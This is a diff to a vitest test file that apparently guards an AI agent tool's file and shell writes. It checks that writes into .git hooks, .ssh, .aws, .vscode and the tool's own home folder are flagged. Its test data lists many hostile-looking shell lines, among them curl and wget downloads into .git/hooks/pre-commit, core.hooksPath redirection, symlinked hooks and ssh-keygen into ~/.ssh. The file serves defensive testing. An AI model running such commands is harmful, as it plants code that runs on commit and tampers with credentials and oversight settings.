@@ -2,12 +2,23 @@ import { mkdirSync, mkdtempSync, rmSync, symlinkSync } from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 
-import { afterAll, describe, expect, it } from 'vitest'
+import { afterAll, describe, expect, it, vi } from 'vitest'
 
-import { declaredWriteEscalation, expandBraces, shellEscalations } from '../path-escalation.js'
+import {
+	declaredWriteEscalation,
+	expandBraces,
+	protectedRoots,
+	shellEscalations,
+} from '../path-escalation.js'
 
 const base = mkdtempSync(join(tmpdir(), 'namzu-path-escalation-'))
-afterAll(() => rmSync(base, { recursive: true, force: true }))
+// The Namzu home is the one `HOME` names, so a managed worktree is judged against it.
+vi.stubEnv('HOME', base)
+vi.stubEnv('NAMZU_HOME', '')
+afterAll(() => {
+	vi.unstubAllEnvs()
+	rmSync(base, { recursive: true, force: true })
+})
 
 // A managed worktree lies under `.namzu` by construction.
 const worktree = join(base, '.namzu', 'projects', 'p', 'worktrees', 'w')
@@ -196,4 +207,271 @@ describe('a shell write into the session scratch folder', () => {
 		).not.toEqual([])
 		expect((await reach('printf a > $NAMZU_SCRATCH/x', null)).outsidePaths).not.toEqual([])
 	})
+})
+
+describe('a root whose own path is protected', () => {
+	const project = join(base, 'project')
+	const kinds: readonly (readonly [string, string])[] = [
+		['the Namzu home', join(base, 'home', '.namzu')],
+		['a .git folder', join(project, '.git')],
+		['a project .namzu', join(project, '.namzu')],
+		['a .vscode folder', join(project, '.vscode')],
+		['an .ssh folder', join(base, 'home', '.ssh')],
+		['an .aws folder', join(base, 'home', '.aws')],
+	]
+	for (const [, dir] of kinds) mkdirSync(dir, { recursive: true })
+	mkdirSync(join(project, 'src'), { recursive: true })
+
+	for (const [label, dir] of kinds) {
+		const file = join(dir, 'file.txt')
+		it(`asks for a file tool write when ${label} is an added root`, async () => {
+			expect(await declaredWriteEscalation([project, dir], file)).toBe(file)
+		})
+		it(`asks for a file tool write when ${label} is the working directory`, async () => {
+			expect(await declaredWriteEscalation([dir], file)).toBe(file)
+			expect(await declaredWriteEscalation([dir], 'file.txt')).toBe(file)
+		})
+		it(`asks for a shell write when ${label} is an added root`, async () => {
+			const found = await shellEscalations(`touch ${file}`, 'bash', {
+				roots: [project, dir],
+				reviewOutside: true,
+			})
+			expect(found.protectedPaths).toEqual([file])
+		})
+		it(`asks for a shell write when ${label} is the working directory`, async () => {
+			const found = await shellEscalations('echo x > file.txt', 'bash', {
+				roots: [dir],
+				cwd: dir,
+				reviewOutside: true,
+			})
+			expect(found.protectedPaths).toEqual([file])
+		})
+	}
+
+	it('asks through a symlinked added root that leads into a protected folder', async () => {
+		const link = join(elsewhere, 'link-to-home')
+		symlinkSync(join(base, 'home', '.namzu'), link)
+		expect(await declaredWriteEscalation([project, link], join(link, 'config.yaml'))).toBeDefined()
+	})
+
+	it('leaves the parent of a .git folder as before: ordinary files pass, .git still asks', async () => {
+		expect(await declaredWriteEscalation([project], 'src/a.ts')).toBeUndefined()
+		expect(await declaredWriteEscalation([project], '.git/hooks/pre-commit')).toBeDefined()
+	})
+
+	it('leaves a home folder as an added root unchanged', async () => {
+		const home = join(base, 'home')
+		expect(await declaredWriteEscalation([project, home], join(home, 'notes.txt'))).toBeUndefined()
+		expect(await declaredWriteEscalation([project, home], join(home, '.ssh', 'id'))).toBeDefined()
+		expect(await declaredWriteEscalation([project, home], join(home, '.bashrc'))).toBeDefined()
+	})
+
+	it('keeps the managed worktree excuse, and its own .git and .namzu stay protected', async () => {
+		expect(await declaredWriteEscalation([worktree], join(worktree, 'src', 'a.ts'))).toBeUndefined()
+		expect(
+			await declaredWriteEscalation([worktree], join(worktree, '.git', 'hooks', 'x')),
+		).toBeDefined()
+		expect(
+			await declaredWriteEscalation([worktree], join(worktree, '.namzu', 'settings.json')),
+		).toBeDefined()
+	})
+
+	it('does not excuse a look-alike worktree whose home sits under a protected folder', async () => {
+		const fake = join(project, '.git', 'projects', 'p', 'worktrees', 'w')
+		mkdirSync(fake, { recursive: true })
+		expect(await declaredWriteEscalation([fake], join(fake, 'a.txt'))).toBeDefined()
+	})
+
+	it('names the protected roots among a list, and not a managed worktree', () => {
+		expect(
+			protectedRoots([project, join(project, '.git'), worktree, join(base, 'home', '.ssh')]),
+		).toEqual([join(project, '.git'), join(base, 'home', '.ssh')])
+	})
+
+	it('keeps the excuse for a folder inside a managed worktree, used as the working directory or an added root', async () => {
+		const sub = join(worktree, 'pkg')
+		mkdirSync(sub, { recursive: true })
+		expect(await declaredWriteEscalation([sub], 'a.ts')).toBeUndefined()
+		expect(await declaredWriteEscalation([project, sub], join(sub, 'a.ts'))).toBeUndefined()
+		const found = await shellEscalations('touch a.ts', 'bash', {
+			roots: [sub],
+			cwd: sub,
+			reviewOutside: true,
+		})
+		expect(found.protectedPaths).toEqual([])
+		expect(protectedRoots([sub])).toEqual([])
+		// What is protected inside the worktree stays protected, even as a root.
+		expect(await declaredWriteEscalation([join(worktree, '.git')], 'x')).toBeDefined()
+		expect(await declaredWriteEscalation([join(worktree, '.namzu')], 'x')).toBeDefined()
+	})
+
+	it('does not excuse a .namzu folder that is not the Namzu home', async () => {
+		const planted = join(base, 'repoB', '.namzu', 'projects', 's', 'worktrees', 'n')
+		mkdirSync(join(planted, 'pkg'), { recursive: true })
+		expect(await declaredWriteEscalation([planted], 'x')).toBeDefined()
+		expect(await declaredWriteEscalation([join(planted, 'pkg')], 'x')).toBeDefined()
+	})
+
+	it('does not excuse a worktree whose slug or name is itself a protected folder name', async () => {
+		const gitNamed = join(base, '.namzu', 'projects', 's', 'worktrees', '.git')
+		mkdirSync(join(gitNamed, 'hooks'), { recursive: true })
+		expect(await declaredWriteEscalation([join(gitNamed, 'hooks')], 'pre-commit')).toBeDefined()
+		expect(await declaredWriteEscalation([gitNamed], 'hooks/pre-commit')).toBeDefined()
+		const slugNamed = join(base, '.namzu', 'projects', '.git', 'worktrees', 'n')
+		mkdirSync(slugNamed, { recursive: true })
+		expect(await declaredWriteEscalation([slugNamed], 'x')).toBeDefined()
+	})
+})
+
+describe('a download, copy or unpack that writes a protected file', () => {
+	const project = join(base, 'dl-project')
+	const home = join(base, '.namzu')
+	mkdirSync(join(project, '.git', 'hooks'), { recursive: true })
+	mkdirSync(home, { recursive: true })
+	const asks = async (line: string, roots: readonly string[], cwd?: string) => {
+		const found = await shellEscalations(line, 'bash', {
+			roots,
+			...(cwd !== undefined ? { cwd } : {}),
+			reviewOutside: false,
+		})
+		return found.protectedPaths.length > 0
+	}
+	const inRepo: readonly string[] = [
+		'curl -o .git/hooks/pre-commit http://x',
+		'curl -o.git/hooks/pre-commit http://x',
+		'curl --output=.git/hooks/pre-commit http://x',
+		'curl --output-dir .git/hooks -O http://x/pre-commit',
+		'wget -O .git/hooks/pre-commit http://x',
+		'wget -P .git/hooks http://x',
+		'dd if=/tmp/h of=.git/hooks/pre-commit',
+		'install /tmp/h .git/hooks/pre-commit',
+		'install -t .git/hooks /tmp/h',
+		'tar -C .git/hooks -xf a.tar',
+		'tar xf a.tar -C .git/hooks',
+		'tar -cf .git/hooks/pre-commit src',
+		'unzip a.zip -d .git/hooks',
+		'rsync -a f .git/hooks/',
+		'git clone /tmp/x .git/hooks/y',
+		'git -C .git clone /tmp/x y',
+	]
+	for (const line of inRepo) {
+		it(`asks for \`${line}\``, async () => {
+			expect(await asks(line, [project], project)).toBe(true)
+		})
+	}
+
+	it('asks when the Namzu home is the working directory and the target is relative', async () => {
+		for (const line of [
+			`curl -o ${join(home, 'settings.json')} http://x`,
+			'dd if=/tmp/h of=settings.json',
+			'install /etc/hostname settings.json',
+			'tar -xf a.tar',
+			'unzip a.zip',
+			'wget http://x',
+			'rsync -a f ./',
+			'git clone /tmp/x y',
+		])
+			expect(await asks(line, [project, home], home)).toBe(true)
+	})
+
+	it('leaves ordinary downloads and unpacks into the project alone', async () => {
+		for (const line of [
+			'curl -o out.json http://x',
+			'curl http://x',
+			'wget -O out.txt http://x',
+			'dd if=a of=b',
+			'tar -C src -xf a.tar',
+			'tar -tf a.tar',
+			'unzip -l a.zip',
+			'rsync -a src/ dist/',
+			'git clone /tmp/x vendor/y',
+		])
+			expect(await asks(line, [project], project)).toBe(false)
+	})
+})
+
+describe('valued flags, rsync filters and the other writers that plant a protected file', () => {
+	const project = join(base, 'flags-project')
+	const home = join(base, '.namzu')
+	mkdirSync(join(project, '.git', 'hooks'), { recursive: true })
+	mkdirSync(join(home, 'skills'), { recursive: true })
+	const run = async (line: string, roots: readonly string[], reviewOutside: boolean) =>
+		shellEscalations(line, 'bash', { roots, cwd: project, reviewOutside })
+	const modes: readonly [string, readonly string[], boolean][] = [
+		['not reviewing outside', [project], false],
+		['reviewing outside', [project], true],
+		['with the Namzu home added', [project, home], false],
+	]
+
+	const hostile: readonly string[] = [
+		`git clone ./src ${join(home, 'skills', 'x')}`,
+		`git clone --depth 1 ./src ${join(home, 'skills', 'x')}`,
+		`git clone --branch main ./src ${join(home, 'skills', 'x')}`,
+		'git clone -b main ./src .git/hooks/x',
+		`git clone -o up ./src ${join(home, 'skills', 'x')}`,
+		`git clone -c a=b ./src ${join(home, 'skills', 'x')}`,
+		`git clone -q --depth 1 ./src ${join(home, 'skills', 'x')}`,
+		`git clone --depth 1 https://example.test/a/b.git ${join(home, 'skills', 'x')}`,
+		`git init -b main ${join(home, 'skills', 'x')}`,
+		'git init --template /tmp/t .git/hooks/y',
+		'git init --object-format sha1 .git/hooks/y',
+		'unzip -d.git/hooks a.zip',
+		'unzip -qo a.zip -d.git/hooks',
+		'tar -Af .git/hooks/x.tar a.tar',
+		'tar --append -f .git/hooks/x.tar a',
+		'tar --update -f .git/hooks/x.tar a',
+		'tar --delete -f .git/hooks/x.tar a',
+		'ln -s /tmp/h .git/hooks/pre-commit',
+		'zip -r .git/hooks/pre-commit a',
+		'patch .git/hooks/pre-commit < /tmp/p',
+		'truncate -s0 .git/hooks/pre-commit',
+		"perl -pi -e 's/a/b/' .git/hooks/pre-commit",
+		'sort -o .git/hooks/pre-commit /tmp/h',
+		'openssl rand -out .git/hooks/pre-commit 4',
+		'find . -fprint .git/hooks/x',
+		'git config core.hooksPath /tmp/x',
+		'git config --file .git/config core.hooksPath x',
+		'git -c core.hooksPath=/tmp/x commit -m x',
+		'git archive -o .git/hooks/pre-commit HEAD',
+		'git bundle create .git/hooks/pre-commit HEAD',
+		'git worktree add .git/hooks/x',
+		'aria2c -d .git/hooks http://x',
+		'wget --save-cookies .git/hooks/x http://x',
+	]
+	for (const line of hostile) {
+		for (const [label, roots, review] of modes) {
+			it(`asks for \`${line}\` ${label}`, async () => {
+				const found = await run(line, roots, review)
+				expect(found.protectedPaths.length).toBeGreaterThan(0)
+			})
+		}
+	}
+
+	it('asks for a key written into the home folder of the ssh client', async () => {
+		const found = await run('ssh-keygen -f ~/.ssh/id_x -N ""', [project], false)
+		expect(found.protectedPaths.length).toBeGreaterThan(0)
+	})
+
+	const ordinary: readonly string[] = [
+		'rsync -av --exclude .git ./src/ ./dest/',
+		'rsync -av --delete --exclude node_modules --exclude .git ./ /tmp/out/',
+		'rsync -av --include .vscode src/ dest/',
+		'rsync -av -e ssh src/ dest/',
+		'git clone --depth 1 https://example.test/a/b.git vendor/b',
+		'git clone --branch main ./src vendor/b',
+		'git init -b main fresh',
+		'git config user.name x',
+		'git config --get core.hooksPath',
+		'unzip -d out a.zip',
+		'unzip -ltv a.zip',
+		'ln -s ../a link',
+		'zip -r out.zip a',
+		'sort -o sorted.txt in.txt',
+	]
+	for (const line of ordinary) {
+		it(`leaves \`${line}\` alone`, async () => {
+			const found = await run(line, [project], false)
+			expect(found.protectedPaths).toEqual([])
+		})
+	}
 })
